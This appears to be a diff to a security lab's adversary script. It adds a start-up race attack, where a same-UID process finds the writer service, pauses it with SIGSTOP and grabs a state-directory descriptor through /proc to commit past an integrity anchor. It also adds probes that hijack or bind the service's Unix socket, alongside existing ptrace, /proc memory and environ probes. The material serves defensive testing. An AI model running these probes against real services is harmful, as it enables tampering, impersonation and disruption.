@@ -8,6 +8,11 @@ this is why the import closure alone cannot close the bypass and the OS policy h
 Every probe reports {"ok": bool, "errno": name or null, "detail": str}. "ok" means the attack
 step succeeded. Run as:  python -I -B lab_adversary.py '<json spec>'
 
+With {"mode": "race"} it is started BEFORE the writer: it waits for the writer process to appear,
+stops it with SIGSTOP (a same-UID process may signal it), tries to take a directory descriptor of
+the state directory through /proc/<pid>/root, lets the writer continue, and after the writer is
+ready uses a descriptor it got to commit with the legacy API.
+
 Release decision: NO-GO. Synthetic data only.
 """
 from __future__ import annotations
@@ -17,7 +22,10 @@ import errno
 import json
 import os
 from pathlib import Path
+import signal
+import socket
 import sys
+import time
 
 HERE = Path(__file__).resolve().parent
 sys.path.insert(0, str(HERE))   # root-owned staging directory with the legacy modules
@@ -102,15 +110,6 @@ def legacy_commit_copy_replace(db, key_path):
     return f'committed version {receipt.version} without an anchor intent (copy, legacy apply, rename in place)'
 
 
-def proc_fd_reopen(pid):
-    base = f'/proc/{pid}/fd'
-    for name in sorted(os.listdir(base), key=int):
-        target = os.readlink(f'{base}/{name}')
-        if target.endswith('db.sqlite'):
-            return open_rw(f'{base}/{name}') + f' via fd {name} -> {target}'
-    raise FileNotFoundError(errno.ENOENT, 'no database descriptor open in the writer')
-
-
 def ptrace_seize(pid):
     libc = ctypes.CDLL(None, use_errno=True)
     libc.ptrace.restype = ctypes.c_long
@@ -158,6 +157,26 @@ def rpc_status(sock):
     return f'answered: {reply}'
 
 
+def socket_rename(sock):
+    """Control of the socket path: whoever can rename the socket aside can bind its own at the
+    path and answer the client in the writer's name. Restored at once."""
+    aside = sock + '.aside'
+    os.rename(sock, aside)
+    os.rename(aside, sock)
+    return 'renamed the socket aside and back (could bind its own and impersonate the writer)'
+
+
+def socket_dir_bind(sock):
+    path = os.path.join(os.path.dirname(sock), '.eq3-adv.sock')
+    s = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+    try:
+        s.bind(path)
+        os.unlink(path)
+    finally:
+        s.close()
+    return 'bound a socket in the socket directory'
+
+
 def signal_zero(pid):
     os.kill(pid, 0)
     return 'may send signals (availability: SIGKILL would stop the writer)'
@@ -174,13 +193,15 @@ def main(spec):
         'db_open_rw': first(db_routes, open_rw),
         'key_read': first(key_routes, read_key),
         'proc_fd_list': first([('listdir', (f'/proc/{pid}/fd',))], lambda p: f'{len(os.listdir(p))} fds'),
-        'proc_fd_reopen_db': first([('fd', (pid,))], proc_fd_reopen),
         'proc_root_db_open_rw': first([('proc_root', (proc_root + spec['inside_db'],))], open_rw),
         'proc_mem_open': first([('mem', (f'/proc/{pid}/mem',))], open_ro),
         'proc_environ_read': first([('environ', (f'/proc/{pid}/environ',))], read_file),
         'ptrace_seize': first([('seize', (pid,))], ptrace_seize),
         'pidfd_getfd': first([('pidfd', (pid,))], pidfd_getfd),
         'signal_zero': first([('kill0', (pid,))], signal_zero),
+        'socket_rename': first([('rename', (spec['socket'],))], socket_rename),
+        'socket_dir_bind': first([('bind', (spec['socket'],))], socket_dir_bind),
+        # application layer, not the OS policy: the service answers only the client UID
         'rpc_status_as_service_uid': first([('socket', (spec['socket'],))], rpc_status),
     }
     # last, because it changes the state: the actual bypass of the anchor
@@ -195,5 +216,75 @@ def main(spec):
             'probes': probes}
 
 
+def _is_writer(name, uid, suffix):
+    try:
+        with open(f'/proc/{name}/status') as fh:
+            real_uid = next(line.split()[1] for line in fh if line.startswith('Uid:'))
+        if real_uid != uid:
+            return False
+        with open(f'/proc/{name}/cmdline', 'rb') as fh:
+            return any(arg.endswith(suffix) for arg in fh.read().split(b'\0'))
+    except (OSError, StopIteration):
+        return False
+
+
+def find_writer(marker, deadline):
+    """The writer by its real UID (from /proc/<pid>/status: the /proc/<pid> directory itself is
+    root-owned while a process is not dumpable) and an argv element naming the lab entry point.
+    PIDs are allocated in order, so the newest few PIDs (kernel.ns_last_pid, readable by anyone)
+    are polled in a tight loop, with a full /proc scan every few rounds. This process carries the
+    marker in its own spec, so it skips itself."""
+    uid, me, suffix = str(os.getuid()), os.getpid(), b'/' + marker
+    rounds = 0
+    while time.monotonic() < deadline:
+        rounds += 1
+        if rounds % 200 == 0:
+            candidates = [n for n in os.listdir('/proc') if n.isdigit()]
+        else:
+            with open('/proc/sys/kernel/ns_last_pid') as fh:
+                last = int(fh.read())
+            candidates = [str(pid) for pid in range(last, last - 8, -1) if pid > 0]
+        for name in candidates:
+            if int(name) != me and _is_writer(name, uid, suffix):
+                return int(name)
+    return None
+
+
+def race(spec):
+    """Start-up race: the window between execve and the writer's own hardening."""
+    deadline = time.monotonic() + spec.get('timeout', 30)
+    pid = find_writer(spec['marker'].encode(), deadline)
+    out = {'identity': {'uid': os.getuid(), 'gid': os.getgid(), 'groups': sorted(os.getgroups())},
+           'seen': pid is not None}
+    if pid is None:
+        return out
+    stopped = False
+    try:
+        os.kill(pid, signal.SIGSTOP)
+        stopped = True
+    except OSError as exc:
+        out['stop'] = result(False, exc)
+    try:
+        out['fd_dir_owner_at_first_sight'] = os.stat(f'/proc/{pid}/fd').st_uid
+        dirfd = os.open(f'/proc/{pid}/root{spec["inside_state"]}', os.O_RDONLY | os.O_DIRECTORY)
+        out['dirfd'] = result(True, detail='kept a descriptor of the state directory')
+    except OSError as exc:
+        dirfd = None
+        out['dirfd'] = result(False, exc)
+    finally:
+        if stopped:
+            os.kill(pid, signal.SIGCONT)
+    out['stopped'] = stopped
+    while not os.path.exists(spec['go']) and time.monotonic() < deadline:
+        time.sleep(0.02)
+    if dirfd is not None:
+        base = f'/proc/self/fd/{dirfd}'
+        out['legacy_commit'] = first([('held_dirfd', (f'{base}/db.sqlite', f'{base}/key'))],
+                                     legacy_commit_copy_replace)
+        os.close(dirfd)
+    return out
+
+
 if __name__ == '__main__':
-    print(json.dumps(main(json.loads(sys.argv[1])), sort_keys=True))
+    spec = json.loads(sys.argv[1])
+    print(json.dumps(race(spec) if spec.get('mode') == 'race' else main(spec), sort_keys=True))
